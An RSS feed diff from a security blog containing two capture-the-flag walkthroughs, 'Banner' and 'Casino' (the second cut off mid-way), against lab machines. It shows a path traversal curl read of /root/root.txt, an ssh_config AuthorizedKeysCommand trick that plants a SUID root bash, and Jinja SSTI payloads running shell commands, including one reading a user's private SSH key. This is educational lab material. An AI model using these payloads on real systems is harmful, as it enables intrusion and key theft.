@@ -1,219 +1,982 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Http on Null Blog</title>
     <link>https://nvru.github.io/tags/http/</link>
     <description>Recent content in Http on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Sat, 29 Aug 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/http/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Sat, 29 Aug 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/http/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>Banner - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/banner/</link>
       <pubDate>Sat, 29 Aug 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/banner/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform:&lt;/strong&gt; HackMyVM&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; &lt;code&gt;Easy&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS:&lt;/strong&gt; &lt;code&gt;Linux&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target IP:&lt;/strong&gt; &lt;code&gt;10.10.10.4&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify the exposed services, obtain initial access through FTP and SSH, and ultimately escalate privileges to root.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan&#34;&gt;RustScan&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.4 -- -sC -sV -A -oN nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;21/tcp   open  ftp     vsftpd 2.0.8 or later
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp   open  ssh     OpenSSH 8.4p1 Debian 5+deb11u3
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;8080/tcp open  http    Werkzeug httpd 3.1.6 (Python 3.9.2)
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan identified three exposed services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Banner machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackMyVM</li>
+<li><strong>Difficulty:</strong> <code>Easy</code></li>
+<li><strong>OS:</strong> <code>Linux</code></li>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target IP:</strong> <code>10.10.10.4</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify the exposed services, obtain initial access through FTP and SSH, and ultimately escalate privileges to root.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.4 -- -sC -sV -A -oN nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>21/tcp   open  ftp     vsftpd 2.0.8 or later
+</span></span><span style="display:flex;"><span>22/tcp   open  ssh     OpenSSH 8.4p1 Debian 5+deb11u3
+</span></span><span style="display:flex;"><span>8080/tcp open  http    Werkzeug httpd 3.1.6 (Python 3.9.2)
+</span></span></code></pre></div><p>The scan identified three exposed services:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Port</th>
+					<th>Service</th>
+					<th>Version</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>21</td>
+					<td>FTP</td>
+					<td>vsftpd 2.0.8+</td>
+			</tr>
+			<tr>
+					<td>22</td>
+					<td>SSH</td>
+					<td>OpenSSH 8.4p1</td>
+			</tr>
+			<tr>
+					<td>8080</td>
+					<td>HTTP</td>
+					<td>Werkzeug 3.1.6</td>
+			</tr>
+	</tbody>
+</table>
+<hr>
+<h3 id="http-enumeration">HTTP Enumeration</h3>
+<p>Browsing to the web application on port <strong>8080</strong> displayed a security quiz application.</p>
+<p><img alt="HTTP Homepage" loading="lazy" src="/images/hmv/banner/http.png"></p>
+<p>Inspecting the page source revealed what appeared to be credentials.</p>
+<p><img alt="Source Credentials" loading="lazy" src="/images/hmv/banner/src_creds.png"></p>
+<p>Testing those credentials against the FTP service was successful.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ftp 111@10.10.10.4
+</span></span></code></pre></div><p><img alt="FTP Login" loading="lazy" src="/images/hmv/banner/ftp_111.png"></p>
+<p>After logging in, the FTP server exposed a standard home directory containing <code>.bashrc</code>, <code>.profile</code>, and a file named <code>hint</code>.</p>
+<p><img alt="FTP Home" loading="lazy" src="/images/hmv/banner/ftp_home.png"></p>
+<p>The <code>hint</code> file contained:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Do you know what a banner is?
+</span></span></code></pre></div><p>To determine whether write access was available, I uploaded a test file.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>touch test
+</span></span></code></pre></div><p>The upload succeeded, confirming that the FTP account had write permissions.</p>
+<p><img alt="FTP Upload" loading="lazy" src="/images/hmv/banner/ftp_upload.png"></p>
+<p>The FTP login banner contained the following text:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Clever Owls Make
+</span></span><span style="display:flex;"><span>Elephants : Mice
+</span></span><span style="display:flex;"><span>Amazing Zebras Eat
+</span></span><span style="display:flex;"><span>Snakes Eat Crickets
+</span></span><span style="display:flex;"><span>Wild Elephants Love
+</span></span></code></pre></div><p>Taking the first letter of each word reveals:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>COME
+</span></span><span style="display:flex;"><span>MAZE
+</span></span><span style="display:flex;"><span>SEC
+</span></span><span style="display:flex;"><span>WEL
+</span></span></code></pre></div><p>Reconstructing the words produces the SSH credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>welcome:mazesec
+</span></span></code></pre></div><hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered credentials, SSH access was obtained.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh welcome@10.10.10.4
+</span></span></code></pre></div><p><img alt="SSH Access" loading="lazy" src="/images/hmv/banner/ssh_welcome.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<p>Initial enumeration of the user&rsquo;s home directory did not reveal anything useful, so further system enumeration was performed.</p>
+<p>Two privilege escalation paths were identified.</p>
+<hr>
+<h3 id="method-1---writable-ssh-configuration">Method 1 - Writable SSH Configuration</h3>
+<p>Checking the user&rsquo;s sudo permissions revealed the ability to restart the SSH service as root without supplying a password.</p>
+<p><img alt="Sudo Permissions" loading="lazy" src="/images/hmv/banner/sudo_perm.png"></p>
+<p>Searching for world-writable files owned by root identified an interesting target.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -user root -perm -002 -ls 2&gt;/dev/null
+</span></span></code></pre></div><p><img alt="SSH Config" loading="lazy" src="/images/hmv/banner/found_file.png"></p>
+<p>The file <code>/etc/ssh/ssh_config</code> was writable.</p>
+<p><img alt="Writable ssh_config" loading="lazy" src="/images/hmv/banner/ssh_edit.png"></p>
+<p>Appending the following configuration causes SSH to execute an attacker-controlled script as root.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>AuthorizedKeysCommand /bin/bash /tmp/hello
+</span></span><span style="display:flex;"><span>AuthorizedKeysCommandUser root
+</span></span></code></pre></div><p>The payload creates a SUID Bash binary and installs a root SSH key.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e">#!/usr/bin/env bash
+</span></span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>cp /bin/bash /tmp/rootbash
+</span></span><span style="display:flex;"><span>chown root:root /tmp/rootbash
+</span></span><span style="display:flex;"><span>chmod <span style="color:#ae81ff">4755</span> /tmp/rootbash
+</span></span></code></pre></div><p>Restarting SSH executes the payload.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo /sbin/service sshd restart
+</span></span></code></pre></div><p>After the restart, the SUID binary appeared in <code>/tmp</code>.</p>
+<p><img alt="SUID Bash" loading="lazy" src="/images/hmv/banner/suid_file.png"></p>
+<hr>
+<h3 id="method-2---vulnerable-backup-api">Method 2 - Vulnerable Backup API</h3>
+<p>Continuing manual enumeration revealed an application located in <code>/opt/ctf-game</code>.</p>
+<p><img alt="Found ctf-game" loading="lazy" src="/images/hmv/banner/found_opt.png"></p>
+<p>Reviewing <code>main.py</code> exposed an endpoint named <code>/api/backup</code>.</p>
+<p><img alt="API Source" loading="lazy" src="/images/hmv/banner/src_api_backup.png"></p>
+<p>The backup functionality accepted an arbitrary file path and copied it without validation.</p>
+<p><img alt="Backup Code" loading="lazy" src="/images/hmv/banner/api_backup_code.png"></p>
+<p>Because the application executed as <strong>root</strong>, the endpoint was vulnerable to directory traversal, allowing arbitrary file reads.</p>
+<p><img alt="Traversal" loading="lazy" src="/images/hmv/banner/api_backup_exploit.png"></p>
+<p>For example, the root flag could be retrieved directly.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s <span style="color:#e6db74">&#34;http://10.10.10.4:8080/api/backup?file=../../../../../../../../../../../../../root/root.txt&#34;</span>
+</span></span></code></pre></div><hr>
+<h2 id="root">Root</h2>
+<p>Using either privilege escalation method resulted in root access.</p>
+<p><img alt="Root Shell" loading="lazy" src="/images/hmv/banner/root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>FTP
+</span></span><span style="display:flex;"><span>111:banner
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>SSH
+</span></span><span style="display:flex;"><span>welcome:mazesec
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<h3 id="user">User</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>flag{user-509fe78ad30da7792f576cd3a91a57fc}
+</span></span></code></pre></div><h3 id="root-1">Root</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>flag{root-fc7fb423367bb7fccb411758f06f857a}
+</span></span></code></pre></div><hr>
+<h2 id="attack-path">Attack Path</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>HTTP Enumeration on Port 8080
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>Credentials Discovered in Page Source
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>FTP Access as 111
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>FTP Banner Enumeration
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>Banner Acrostic Reveals SSH Credentials
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>SSH Access as welcome
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>Local Enumeration
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>Privilege Escalation Path 1
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>Writable /etc/ssh/ssh_config
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>AuthorizedKeysCommand Injection
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>Restart SSH Service as Root
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>Root SUID Bash
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>Root Shell
+</span></span></code></pre></div><hr>
+<h2 id="references">References</h2>
+<ul>
+<li><a href="https://owasp.org/www-community/attacks/Path_Traversal">OWASP – Path Traversal</a></li>
+<li><a href="https://manpages.debian.org/bookworm/openssh-server/sshd_config.5.en.html">Debian OpenSSH <code>sshd_config</code> documentation – <code>AuthorizedKeysCommand</code> and <code>AuthorizedKeysCommandUser</code></a></li>
+<li><a href="https://werkzeug.palletsprojects.com/en/stable/">Werkzeug documentation</a></li>
+</ul>
+]]></content:encoded>
     </item>
-    
     <item>
       <title>Casino - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/casino/</link>
       <pubDate>Sat, 15 Aug 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hsm/casino/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform:&lt;/strong&gt; HackSmarter&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; &lt;code&gt;Medium&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS:&lt;/strong&gt; &lt;code&gt;Linux&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.200.81.246&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target IP:&lt;/strong&gt; &lt;code&gt;10.0.31.196&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify the exposed attack surface, obtain initial access, and escalate privileges to root.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan&#34;&gt;RustScan&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.0.31.196 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp   open  http    Werkzeug/3.1.8 Python/3.10.18
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;2222/tcp open  ssh     OpenSSH 8.4p1 Debian
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan revealed three exposed services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Casino machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackSmarter</li>
+<li><strong>Difficulty:</strong> <code>Medium</code></li>
+<li><strong>OS:</strong> <code>Linux</code></li>
+<li><strong>Attacker IP:</strong> <code>10.200.81.246</code></li>
+<li><strong>Target IP:</strong> <code>10.0.31.196</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify the exposed attack surface, obtain initial access, and escalate privileges to root.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.0.31.196 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu
+</span></span><span style="display:flex;"><span>80/tcp   open  http    Werkzeug/3.1.8 Python/3.10.18
+</span></span><span style="display:flex;"><span>2222/tcp open  ssh     OpenSSH 8.4p1 Debian
+</span></span></code></pre></div><p>The scan revealed three exposed services:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Port</th>
+					<th>Service</th>
+					<th>Version</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>22</td>
+					<td>SSH</td>
+					<td>OpenSSH 9.6p1</td>
+			</tr>
+			<tr>
+					<td>80</td>
+					<td>HTTP</td>
+					<td>Werkzeug 3.1.8 (Python 3.10.18)</td>
+			</tr>
+			<tr>
+					<td>2222</td>
+					<td>SSH</td>
+					<td>OpenSSH 8.4p1</td>
+			</tr>
+	</tbody>
+</table>
+<p>The HTTP service appeared to be the primary attack surface, so I began enumerating the web application.</p>
+<hr>
+<h3 id="web-enumeration">Web Enumeration</h3>
+<h4 id="resort-portal">Resort Portal</h4>
+<p>Browsing to port <strong>80</strong> presented a resort guest portal asking for room details to connect to the hotel network.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Please enter your room details to connect to the resort fiber network and access guest services.
+</span></span></code></pre></div><p><img alt="Homepage" loading="lazy" src="/images/hsm/casino/http.png"></p>
+<p>Inspecting the page source revealed a minimized JavaScript file.</p>
+<p><img alt="app.min.js" loading="lazy" src="/images/hsm/casino/app_min_js.png"></p>
+<p>A common trick is to check for source maps. Appending <code>.map</code> to the filename exposed the original source.</p>
+<p><img alt="Source Map" loading="lazy" src="/images/hsm/casino/app_min_js_map.png"></p>
+<p>Inside the source map I found the original file:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>src/api/roomVerification.js
+</span></span></code></pre></div><p><img alt="roomVerification.js" loading="lazy" src="/images/hsm/casino/roomverf_js.png"></p>
+<p>The JavaScript disclosed an API endpoint responsible for verifying room information.</p>
+<p><img alt="API Path" loading="lazy" src="/images/hsm/casino/found_api_path.png"></p>
+<p>Requesting the endpoint returned information about every occupied room.</p>
+<p><img alt="API Response" loading="lazy" src="/images/hsm/casino/curl_api.png"></p>
+<p>One of the returned entries was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>  &#34;checkout&#34;: &#34;2026-08-19&#34;,
+</span></span><span style="display:flex;"><span>  &#34;guest_name&#34;: &#34;Lewis&#34;,
+</span></span><span style="display:flex;"><span>  &#34;id&#34;: 29,
+</span></span><span style="display:flex;"><span>  &#34;room_number&#34;: 232,
+</span></span><span style="display:flex;"><span>  &#34;status&#34;: &#34;occupied&#34;,
+</span></span><span style="display:flex;"><span>  &#34;tier&#34;: &#34;VIP Premium&#34;
+</span></span><span style="display:flex;"><span>}
+</span></span></code></pre></div><p>Using one of the exposed room records successfully authenticated me to the application.</p>
+<p><img alt="Logged in as Lewis" loading="lazy" src="/images/hsm/casino/log_as_lewis.png"></p>
+<hr>
+<h4 id="profile-page">Profile Page</h4>
+<p>After authentication only two features were available:</p>
+<ul>
+<li>Profile</li>
+<li>Logout</li>
+</ul>
+<p>The profile page allowed modification of the <strong>Preferred Display Name / Nickname</strong>.</p>
+<p><img alt="Profile Page" loading="lazy" src="/images/hsm/casino/profile_page.png"></p>
+<p>Since the value was reflected back to the application, I tested for Server-Side Template Injection.</p>
+<p>My first payload was the classic arithmetic test:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span><span style="color:#ae81ff">7</span><span style="color:#f92672">*</span><span style="color:#ae81ff">7</span><span style="color:#75715e">}}</span>
+</span></span></code></pre></div><p>The expression evaluated successfully.</p>
+<p><img alt="SSTI Test" loading="lazy" src="/images/hsm/casino/fam_paylod.png"></p>
+<hr>
+<h4 id="identifying-the-template-engine">Identifying the Template Engine</h4>
+<p><img alt="Template Engine" loading="lazy" src="/images/hsm/casino/checking_engine.png"></p>
+<p>To identify the template engine I used the following payload:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span><span style="color:#ae81ff">7</span><span style="color:#f92672">*</span><span style="color:#e6db74">&#39;7&#39;</span><span style="color:#75715e">}}</span>
+</span></span></code></pre></div><p>The response confirmed the application was using <strong>Twig/Jinja-style</strong> template rendering.</p>
+<p><img alt="Detect Twig" loading="lazy" src="/images/hsm/casino/twig.png"></p>
+<p>This meant arbitrary Python object traversal was possible.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h3 id="ssti-remote-code-execution">SSTI Remote Code Execution</h3>
+<p>Using the SSTI vulnerability, I executed operating system commands directly from the template.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span> request.application.__globals__.__builtins__.__import__<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;os&#39;</span><span style="color:#f92672">)</span>.popen<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;id&#39;</span><span style="color:#f92672">)</span>.read<span style="color:#f92672">()</span> <span style="color:#75715e">}}</span>
+</span></span></code></pre></div><p>The command executed successfully.</p>
+<p><img alt="Command Execution" loading="lazy" src="/images/hsm/casino/id.png"></p>
+<p>I then checked which utilities were available.</p>
+<p>Finding <strong>curl</strong>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span> request.application.__globals__.__builtins__.__import__<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;os&#39;</span><span style="color:#f92672">)</span>.popen<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;which curl&#39;</span><span style="color:#f92672">)</span>.read<span style="color:#f92672">()</span> <span style="color:#75715e">}}</span>
+</span></span></code></pre></div><p><img alt="curl" loading="lazy" src="/images/hsm/casino/found_curl.png"></p>
+<p>Finding <strong>bash</strong>:</p>
+<p><img alt="bash" loading="lazy" src="/images/hsm/casino/found_bash.png"></p>
+<p>Enumerating local users:</p>
+<p><img alt="Users" loading="lazy" src="/images/hsm/casino/usrs.png"></p>
+<p>The filesystem layout strongly suggested the application was running inside a Docker container.</p>
+<p><img alt="Docker" loading="lazy" src="/images/hsm/casino/docker_env.png"></p>
+<p>The user <strong>george</strong> possessed an SSH private key while <strong>david</strong> did not, so I read George&rsquo;s key through the SSTI vulnerability.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span> request.application.__globals__.__builtins__.__import__<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;os&#39;</span><span style="color:#f92672">)</span>.popen<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;cat /home/george/.ssh/id_rsa&#39;</span><span style="color:#f92672">)</span>.read<span style="color:#f92672">()</span> <span style="color:#75715e">}}</span>
